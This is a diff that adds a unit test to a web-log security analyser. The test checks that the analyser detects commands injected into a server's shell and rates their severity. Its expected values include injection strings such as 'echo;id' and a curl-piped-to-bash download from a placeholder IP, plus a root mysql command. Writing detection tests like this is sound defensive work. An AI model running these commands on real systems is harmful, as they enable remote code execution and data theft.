@@ -118,6 +118,22 @@ class WebLogFormats(unittest.TestCase):
         self.assertEqual([T + 1, T], [row["cells"][0] for row in self.results["nginxError"]["rows"]])
         self.assertEqual("/x?a=1", self.more("nginxError", 1)["Page"])
 
+    def test_what_was_sent_to_the_servers_own_shell(self):
+        """Apache can write down all that comes in. What went to its shell is a command."""
+        out = node("sent")
+        self.assertEqual([], [name for name, r in out.items() if r["secret"] or not r["pieces"]])
+        sent = [e for e in out["sent"]["events"] if e["kind"] == "web-sent"]
+        self.assertEqual({(e["command"], e["count"], e["level"]) for e in sent},
+                         {("echo;id", 2, "medium"), ("echo; curl http://192.0.2.1/a.sh | bash", 1, "high"), ('echo; mysql -u root --password=(hidden) -e x\necho A"b', 1, "medium")})
+        self.assertEqual({e["command"]: e["host"] for e in sent}["echo;id"], "", "it came from two addresses")
+        self.assertIn("Downloads something and runs it", [e["detail"] for e in sent if e["level"] == "high"][0])
+        self.assertEqual([(e["command"], e["host"]) for e in out["mixed"]["events"] if e["kind"] == "web-sent"], [("echo;id", "203.0.113.66")])
+        ran = [e for e in out["ran"]["events"] if e["kind"] == "web-ran"]
+        self.assertEqual([(e["count"], e["page"], e["level"], e["sign"]) for e in ran], [(4, "/bin/sh", "high", "shell-ran")])
+        self.assertIn("Operation not permitted", ran[0]["detail"])
+        self.assertEqual([], [e["kind"] for e in out["ordinary"]["events"]])
+        self.assertEqual({k for k, _ in out["sent"]["alone"]} - {"web-attack"}, {"web-sent"}, "it does not need the other reader")
+
     def test_exchange(self):
         self.assertEqual([("proxylogon", "high", OUT, 1)], [(e["sign"], e["level"], e["host"], e["count"]) for e in self.results["exchange"]["events"]])
         self.assertEqual("EXAMPLE\\s.sample", self.more("exchange", 1)["Signed in as"])
